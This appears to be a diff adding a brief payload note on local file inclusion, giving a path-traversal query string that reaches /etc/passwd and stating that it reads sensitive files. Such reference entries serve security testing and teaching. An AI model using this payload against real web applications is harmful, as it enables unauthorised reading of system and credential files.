@@ -1,0 +1,7 @@
+# Local File Inclusion
+
+Payload:
+?page=../../../../etc/passwd
+
+Output:
+Reads sensitive files.
